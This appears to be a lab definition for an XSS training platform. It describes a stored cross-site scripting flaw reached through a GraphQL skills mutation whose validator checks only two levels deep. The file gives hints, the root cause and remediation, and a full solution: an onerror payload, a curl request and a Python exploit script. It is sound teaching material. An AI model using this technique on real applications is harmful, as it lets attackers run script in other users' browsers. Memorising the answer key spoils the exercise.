@@ -1,0 +1,254 @@
+id: graphql-nested-skills-export
+order: 76
+title: Deeply nested skills in the people export
+category: graphql-api
+technique: second-order
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: very-hard
+summary: Members keep their skills up to date through GraphQL; administrators build a people export from them.
+description: |
+  Members keep their **skills** up to date through the GraphQL API, and administrators build a **people export**
+  (**Administration › People export**) from them. Skills are moderated when they are saved: the API answers only
+  whether the update was accepted, never why not.
+
+  Make script run when **Dana Whitfield** builds a people export.
+application:
+  feature: People export (Administration)
+  route: /admin/people-export/[id]
+  method: GraphQL mutation updateSkills → POST /admin/people-export (Build) → GET /admin/people-export/:id
+vulnerable_input:
+  source: GraphQL mutation updateSkills, [SkillInput!]!
+  name: skills[].endorsements[].note
+output_context: HTML element content (server-built export page)
+sink: exportHtml() in src/routes/people-export.js — values written into the export HTML; admin/people-export.ejs prints it with <%- e.html %>
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1287
+    name: Improper Validation of Specified Type of Input
+  - id: CWE-20
+    name: Improper Input Validation
+learning_objectives:
+- Probe a validator that answers only accepted or refused.
+- Find the depth at which a recursive check stops.
+- Follow stored data into a document someone else builds later.
+prerequisites:
+- Completed "Second-order XSS through a batched GraphQL request".
+- Completed "A deprecated input field found by introspection".
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: An alert() dialog opens while Dana views a people export she has just built.
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/people-export/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/people-export
+  - clickAndWait: '#people-export-build'
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-nested-skills-export). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-nested-skills-export", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/graphql/workspace.js
+  - services/app/src/routes/people-export.js
+  region: lab:graphql-nested-skills-export
+  vulnerable: 'Moderation walks the arguments and checks strings (no < or >, up to 60 characters) only two levels deep: a skill and its fields. An endorsement''s note sits a level deeper and is not visited. The export writes skill values into its HTML as stored.'
+  secure: Every string is moderated however deep it sits, and the export HTML-encodes every value.
+  secure_reference: services/app/src/graphql/workspace.js and services/app/src/routes/people-export.js (#region lab:graphql-nested-skills-export, secure branches)
+  data_flow:
+  - 'Oracle: updateSkills answers {accepted: true|false} and nothing else'
+  - 'Source: updateSkills(skills: [{name, level, endorsements: [{from, note: "<img …>"}]}])'
+  - 'Filter: skillsAccepted() — walk(value, depth) checks strings only while depth <= 2'
+  - 'Storage: member_skills (JSON)'
+  - 'Sink: Dana selects Build → exportHtml() writes the note raw → /admin/people-export/:id'
+  root_cause: |
+    The validator had a depth limit (to keep it cheap) and the schema allowed values deeper than the limit. The
+    export trusted the validator and wrote stored values into HTML.
+  remediation: |
+    Validate every leaf of the input (or limit the schema's depth instead of the validator's), and encode values
+    when you build HTML from them, whoever stored them.
+hints:
+- 'accepted: false says nothing about which value was refused. Move the same markup around and watch the answer.'
+- Introspect SkillInput. How deep does the input go?
+- The export is built later, by an administrator, from what is stored.
+solution:
+  payload: '[{"name": "Design systems", "level": 5, "endorsements": [{"from": "grace.adeyemi", "note": "<img src=x onerror=alert(document.domain)>"}]}]'
+  walkthrough: |
+    1. (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) Introspection: `SkillInput` has `name`, `level` and `endorsements` (`EndorsementInput`: `from`,
+       `note`). `updateSkills` answers `{"accepted": …}` only.
+    2. Markup in a skill name → `accepted: false`. The same markup one level deeper, in an endorsement's note:
+       `request.json`:
+       ```json
+       {
+        "query": "mutation U($skills: [SkillInput!]!) { updateSkills(skills: $skills) { accepted } }",
+        "variables": {
+         "skills": [
+          {
+           "name": "Design systems",
+           "level": 5,
+           "endorsements": [
+            {
+             "from": "grace.adeyemi",
+             "note": "<img src=x onerror=alert(document.domain)>"
+            }
+           ]
+          }
+         ]
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `accepted: true`, and `mySkills` shows the note as sent.
+    3. Administrators build the people export from stored skills. Run the victim simulation: Dana builds an export,
+       the note is written into it raw and the dialog opens.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Deeply nested skills in the people export: solution script.
+
+    updateSkills answers accepted: true or false and nothing else. Moderation checks strings two levels deep: a skill's
+    name, not an endorsement's note. Administrators build the people export from the stored skills."""
+    LAB = 'graphql-nested-skills-export'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    UPDATE = 'mutation U($skills: [SkillInput!]!) { updateSkills(skills: $skills) { accepted } }'
+    IMG = '<img src=x onerror=alert(document.domain)>'
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Markup in a skill name: accepted false (no reason given).')
+    print('  ', gql(alex, UPDATE, {'skills': [{'name': f'Figma {IMG}', 'level': 5}]})['data'])
+
+    step('2. Markup one level deeper, in an endorsement note: accepted true.')
+    skills = [{'name': 'Design systems', 'level': 5, 'endorsements': [{'from': 'grace.adeyemi', 'note': IMG}]}]
+    print('  ', gql(alex, UPDATE, {'skills': skills})['data'])
+    print('   stored:', gql(alex, '{ mySkills { name endorsements { from note } } }')['data'])
+
+    step('3. Dana builds the people export.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /people
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation U($skills: [SkillInput!]!) { updateSkills(skills: $skills) { accepted } }'
+        variables:
+          skills:
+          - name: Design systems
+            level: 5
+            endorsements:
+            - from: grace.adeyemi
+              note: <img src=x onerror=alert(document.domain)>
